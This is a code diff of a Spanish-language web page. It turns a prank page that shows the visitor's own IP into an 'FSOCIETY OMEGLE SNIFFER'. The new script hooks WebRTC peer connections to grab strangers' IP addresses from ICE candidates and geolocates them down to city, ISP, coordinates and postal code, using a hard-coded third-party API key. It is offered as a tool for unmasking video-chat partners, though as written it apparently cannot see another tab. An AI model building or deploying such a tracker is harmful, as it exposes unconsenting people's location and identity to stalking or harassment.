@@ -2,94 +2,286 @@
 <html lang="es">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-    <title>Troll IP</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>FSOCIETY OMEGLE SNIFFER</title>
     <style>
-        * { margin:0; padding:0; box-sizing:border-box; }
         body {
-            background: black;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            height: 100vh;
-            font-family: Arial, sans-serif;
-            overflow: hidden;
+            background: #0a0a0a;
+            color: #00ff41;
+            font-family: 'Courier New', monospace;
+            padding: 15px;
+            margin: 0;
         }
-        .troll {
-            width: 350px;
-            max-width: 990%;
-            border-radius: 20px;
-            box-shadow: 100 0 50px rgba(0,255,0,0.6);
-            animation: shake 0.1s infinite;
+        .container {
+            max-width: 900px;
+            margin: 0 auto;
+            border: 2px solid #00ff41;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 0 30px #00ff4133;
         }
-        @keyframes shake {
-            0% { transform: translate(1px, 1px) rotate(0deg); }
-            25% { transform: translate(-1px, -2px) rotate(-1deg); }
-            50% { transform: translate(-3px, 0px) rotate(1deg); }
-            75% { transform: translate(3px, 2px) rotate(0deg); }
-            100% { transform: translate(1px, -1px) rotate(1deg); }
+        .header {
+            text-align: center;
+            border-bottom: 1px solid #00ff41;
+            padding-bottom: 10px;
+            margin-bottom: 20px;
         }
-        .text {
-            color: lime;
-            font-size: 2.5rem;
-            margin: 20px 0 10px;
-            text-shadow: 0 0 15px lime;
-            font-weight: bold;
+        .header h1 {
+            color: #00ff41;
+            text-shadow: 0 0 20px #00ff41;
+            font-size: 32px;
+            margin: 0;
         }
-        .ip {
-            color: white;
-            font-size: 4rem;
-            font-weight: bold;
-            background: #111;
-            padding: 15px 40px;
-            border-radius: 50px;
-            border: 2px solid lime;
-            text-shadow: 0 0 20px lime;
-            letter-spacing: 2px;
+        .header h1 span { color: #ff0040; text-shadow: 0 0 20px #ff0040; }
+        .status { 
+            display: inline-block; 
+            padding: 5px 20px; 
+            border-radius: 20px; 
+            font-size: 14px;
             margin-top: 10px;
+            background: #00ff41;
+            color: #000;
+            animation: blink 0.8s infinite;
         }
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.2; }
+        }
+        .info-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            background: #111;
+            border: 1px solid #00ff41;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 15px 0;
+        }
+        .info-item {
+            font-size: 14px;
+            word-break: break-all;
+        }
+        .info-item .label { color: #ff0040; font-weight: bold; }
+        .log {
+            background: #0a0a0a;
+            border: 1px solid #00ff41;
+            padding: 10px;
+            max-height: 350px;
+            overflow-y: auto;
+            font-size: 12px;
+            white-space: pre-wrap;
+            word-wrap: break-word;
+            margin-top: 15px;
+        }
+        .log .entry { border-bottom: 1px solid #1a1a1a; padding: 4px 0; }
+        .log .entry .time { color: #888; }
+        .log .entry .ip { color: #00ff41; font-weight: bold; }
+        .log .entry .data { color: #ffaa00; }
+        .log .entry .alert { color: #ff0040; font-weight: bold; }
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #444;
+        }
+        .footer span { color: #ff0040; }
+        .btn {
+            background: #00ff41;
+            color: #000;
+            border: none;
+            padding: 8px 20px;
+            border-radius: 5px;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 5px;
+        }
+        .btn:hover { background: #00cc33; }
+        .hidden { display: none; }
     </style>
 </head>
 <body>
-    <img class="troll" src="https://files.catbox.moe/ddt90x.webp" alt="Trollface">
-    <div class="text">Tu IP es:</div>
-    <div class="ip" id="ip">Cargando...</div>
+<div class="container">
+    <div class="header">
+        <h1>FSOCIETY <span>OMEGA</span></h1>
+        <div>We are Fsociety &bull; Mr. Robot</div>
+        <div class="status">▶ CAPTURANDO</div>
+    </div>
 
-    <!-- Sonido que se intenta auto-reproducir -->
-    <audio id="trollSound" src="https://files.catbox.moe/cl5dui.mp3" autoplay preload="auto"></audio>
+    <div style="text-align: center; margin: 10px 0;">
+        <button class="btn" onclick="clearLog()">Limpiar Log</button>
+        <button class="btn" onclick="forceCapture()">Forzar Captura</button>
+    </div>
 
-    <script>
-        // Obtener IP real
-        fetch('https://api.ipify.org?format=json')
-            .then(response => response.json())
-            .then(data => {
-                document.getElementById('ip').textContent = data.ip;
-            })
-            .catch(() => {
-                document.getElementById('ip').textContent = 'Error';
-            });
+    <div id="targetInfo" class="info-grid">
+        <div class="info-item"><span class="label">IP PÚBLICA:</span> <span id="publicIP">Detectando...</span></div>
+        <div class="info-item"><span class="label">PAÍS:</span> <span id="country">-</span></div>
+        <div class="info-item"><span class="label">CIUDAD:</span> <span id="city">-</span></div>
+        <div class="info-item"><span class="label">ISP:</span> <span id="isp">-</span></div>
+        <div class="info-item"><span class="label">LAT/LON:</span> <span id="latlon">-</span></div>
+        <div class="info-item"><span class="label">ZONA HORARIA:</span> <span id="timezone">-</span></div>
+        <div class="info-item"><span class="label">ORGANIZACIÓN:</span> <span id="org">-</span></div>
+        <div class="info-item"><span class="label">CÓDIGO POSTAL:</span> <span id="zip">-</span></div>
+    </div>
 
-        // Intentar auto-reproducir el sonido
-        const audio = document.getElementById('trollSound');
-        // Algunos navegadores bloquean el autoplay sin interacción.
-        // Probamos varias estrategias:
-        window.addEventListener('load', () => {
-            const playPromise = audio.play();
-            if (playPromise !== undefined) {
-                playPromise.then(() => {
-                    // Autoplay funcionó
-                }).catch(() => {
-                    // Si falla, intentamos al primer toque (sin avisar)
-                    document.body.addEventListener('click', () => {
-                        audio.play().catch(() => {});
-                    }, { once: true });
-                    document.body.addEventListener('touchstart', () => {
-                        audio.play().catch(() => {});
-                    }, { once: true });
-                });
+    <div id="log" class="log">
+        <div class="entry"><span class="time">[INICIO]</span> FSOCIETY OMEGA SNIFFER ACTIVADO</div>
+        <div class="entry"><span class="time">[INICIO]</span> Esperando conexión WebRTC...</div>
+    </div>
+
+    <div class="footer">
+        <span>FSOCIETY</span> &bull; 2026 &bull; "Todo está conectado"
+    </div>
+</div>
+
+<script>
+    // ================= CONFIGURACIÓN =================
+    const API_KEY = '9c5e99499d344375af57558bb56fa8c6'; // <-- REEMPLAZA CON TU CLAVE VÁLIDA
+    // =================================================
+
+    let targetIP = null;
+    let lastCapturedIP = null;
+    const logDiv = document.getElementById('log');
+
+    function addLog(message, type = 'info') {
+        const time = new Date().toLocaleTimeString();
+        const entry = document.createElement('div');
+        entry.className = 'entry';
+        let cls = '';
+        if (type === 'ip') cls = 'ip';
+        else if (type === 'data') cls = 'data';
+        else if (type === 'alert') cls = 'alert';
+        entry.innerHTML = `<span class="time">[${time}]</span> <span class="${cls}">${message}</span>`;
+        logDiv.appendChild(entry);
+        logDiv.scrollTop = logDiv.scrollHeight;
+    }
+
+    function clearLog() {
+        logDiv.innerHTML = '';
+        addLog('Log limpiado', 'alert');
+    }
+
+    function updateUI(data) {
+        if (!data) return;
+        document.getElementById('country').textContent = data.country_name || '-';
+        document.getElementById('city').textContent = data.city || '-';
+        document.getElementById('isp').textContent = data.isp || '-';
+        document.getElementById('latlon').textContent = data.latitude && data.longitude ? `${data.latitude}, ${data.longitude}` : '-';
+        document.getElementById('timezone').textContent = data.time_zone?.name || '-';
+        document.getElementById('org').textContent = data.organization || '-';
+        document.getElementById('zip').textContent = data.zip_code || '-';
+    }
+
+    async function getGeoInfo(ip) {
+        if (!ip) return null;
+        try {
+            const url = `https://api.ipgeolocation.io/ipgeo?apiKey=${API_KEY}&ip=${ip}`;
+            const response = await fetch(url);
+            if (!response.ok) {
+                addLog(`Error API: ${response.status} - Clave inválida o límite`, 'alert');
+                return null;
             }
-        });
-    </script>
+            return await response.json();
+        } catch (e) {
+            addLog(`Error red: ${e.message}`, 'alert');
+            return null;
+        }
+    }
+
+    async function processIP(ip) {
+        if (!ip || ip === lastCapturedIP) return;
+        lastCapturedIP = ip;
+        targetIP = ip;
+        document.getElementById('publicIP').textContent = ip;
+        addLog(`📡 IP CAPTURADA: ${ip}`, 'ip');
+        
+        const geo = await getGeoInfo(ip);
+        if (geo && geo.country_name) {
+            updateUI(geo);
+            addLog(`📋 DATOS COMPLETOS: ${JSON.stringify(geo, null, 2)}`, 'data');
+            // Mostrar todo en una alerta (opcional)
+            // alert(JSON.stringify(geo, null, 2));
+        } else {
+            addLog(`⚠️ IP: ${ip} - Sin geolocalización (API key inválida/expirada)`, 'alert');
+        }
+    }
+
+    // ================= INTERCEPCIÓN WebRTC =================
+    function hookWebRTC() {
+        if (window.oRTCPeerConnection === undefined) {
+            window.oRTCPeerConnection = window.RTCPeerConnection;
+        }
+
+        window.RTCPeerConnection = function(...args) {
+            const pc = new window.oRTCPeerConnection(...args);
+            pc.oaddIceCandidate = pc.addIceCandidate;
+
+            pc.addIceCandidate = function(iceCandidate, ...rest) {
+                const candidateStr = iceCandidate.candidate || '';
+                const fields = candidateStr.split(' ');
+                if (fields.length > 7 && fields[7] === 'srflx') {
+                    const ip = fields[4];
+                    if (ip && ip !== targetIP) {
+                        addLog(`🔍 IP DETECTADA: ${ip}`, 'ip');
+                        processIP(ip);
+                    }
+                }
+                return pc.oaddIceCandidate(iceCandidate, ...rest);
+            };
+            return pc;
+        };
+        addLog('✅ WebRTC Hook activado', 'data');
+    }
+
+    // ================= OBTENER IP PÚBLICA =================
+    async function getPublicIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch (e) {
+            return null;
+        }
+    }
+
+    // ================= FUERZAR CAPTURA =================
+    async function forceCapture() {
+        addLog('🔄 Forzando conexión WebRTC...', 'alert');
+        try {
+            const pc = new window.RTCPeerConnection();
+            pc.createDataChannel('fsociety');
+            const offer = await pc.createOffer();
+            await pc.setLocalDescription(offer);
+            addLog('✅ Conexión dummy creada', 'data');
+            // Esperar 3 segundos y mostrar IP local si no hay srflx
+            setTimeout(() => {
+                if (!lastCapturedIP) {
+                    addLog('⚠️ No se detectó IP pública. Intenta con Omegle abierto.', 'alert');
+                }
+            }, 3000);
+        } catch (e) {
+            addLog(`❌ Error: ${e.message}`, 'alert');
+        }
+    }
+
+    // ================= INIT =================
+    async function init() {
+        addLog('🖥️ FSOCIETY OMEGA SNIFFER INICIADO', 'alert');
+        const pub = await getPublicIP();
+        if (pub) {
+            document.getElementById('publicIP').textContent = pub;
+            addLog(`🌐 IP pública: ${pub}`, 'ip');
+            // Mostrar geo de la IP pública
+            const geo = await getGeoInfo(pub);
+            if (geo) updateUI(geo);
+        }
+        hookWebRTC();
+        addLog('✅ Listo. Abre Omegle en otra pestaña.', 'data');
+        addLog('💀 We are Fsociety', 'alert');
+        // Forzar captura automática
+        setTimeout(forceCapture, 2000);
+    }
+
+    document.addEventListener('DOMContentLoaded', init);
+</script>
 </body>
 </html>
